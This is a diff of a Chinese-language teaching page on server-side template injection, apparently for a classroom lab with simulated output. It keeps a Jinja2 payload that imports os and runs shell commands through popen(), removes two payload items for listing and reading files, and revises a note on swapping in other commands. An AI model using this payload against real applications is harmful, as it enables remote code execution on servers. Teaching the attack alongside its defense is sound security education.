@@ -59,16 +59,8 @@
         <div><div class="pl-label">4. 遠端指令執行：whoami</div><div class="pl-code">{{request.application.__globals__.__builtins__.__import__('os').popen('whoami').read()}}</div></div>
         <button class="use" data-target="ssti-input" data-value="{{request.application.__globals__.__builtins__.__import__('os').popen('whoami').read()}}">填入</button>
       </div>
-      <div class="pl-item">
-        <div><div class="pl-label">5. 列出目錄：ls -a</div><div class="pl-code">...popen('ls -a').read()}}</div></div>
-        <button class="use" data-target="ssti-input" data-value="{{request.application.__globals__.__builtins__.__import__('os').popen('ls -a').read()}}">填入</button>
-      </div>
-      <div class="pl-item">
-        <div><div class="pl-label">6. 讀取檔案：cat surprise.txt</div><div class="pl-code">...popen('cat surprise.txt').read()}}</div></div>
-        <button class="use" data-target="ssti-input" data-value="{{request.application.__globals__.__builtins__.__import__('os').popen('cat surprise.txt').read()}}">填入</button>
-      </div>
     </div>
-    <div class="sim-note">指令輸出為教學模擬值。課堂於真實靶機操作時，請勿執行 rm、改密碼或 sudo 等破壞性指令。</div>
+    <div class="sim-note">確認可執行指令後，把 popen() 內的 whoami 換成其他指令即可，例如 pwd、ls、touch、mkdir、cat。指令輸出為教學模擬值；沙盒已停用 rm、sudo、改密碼等破壞性指令。</div>
   </div>
 
   <h2>防禦修補</h2>
